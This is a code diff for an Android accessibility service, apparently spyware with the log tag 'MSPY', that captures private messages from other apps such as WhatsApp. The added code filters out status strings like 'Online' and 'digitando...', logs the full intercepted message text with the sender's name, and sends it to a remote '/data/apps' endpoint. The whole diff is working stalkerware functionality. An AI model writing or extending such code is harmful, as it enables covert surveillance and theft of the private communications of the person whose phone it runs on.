@@ -39,8 +39,20 @@ public class AccessibilityCollectorService extends AccessibilityService {
         if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED ||
             event.getEventType() == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
             
-            CharSequence text = event.getText().isEmpty() ? null : event.getText().get(0);
-            if (text == null || text.toString().trim().isEmpty()) return;
+            if (event.getText().isEmpty()) return;
+            
+            String messageText = null;
+            for (CharSequence t : event.getText()) {
+                if (t != null && !t.toString().trim().isEmpty()) {
+                    String str = t.toString().trim();
+                    if (!str.equals("Online") && !str.contains("visto por último") && !str.equals("digitando...") && !str.equals("WhatsApp")) {
+                        messageText = str;
+                        break;
+                    }
+                }
+            }
+            
+            if (messageText == null || messageText.isEmpty()) return;
             
             String sender = extractSender(event);
             
@@ -49,10 +61,10 @@ public class AccessibilityCollectorService extends AccessibilityService {
             payload.addProperty("package_name", pkg);
             payload.addProperty("contact_name", sender);
             payload.addProperty("sender", sender);
-            payload.addProperty("text_content", text.toString());
+            payload.addProperty("text_content", messageText);
             payload.addProperty("timestamp", System.currentTimeMillis());
             
-            android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + text.toString().substring(0, Math.min(50, text.length())));
+            android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + messageText);
             
             executor.execute(() -> apiClient.sendData("/data/apps", payload));
         }
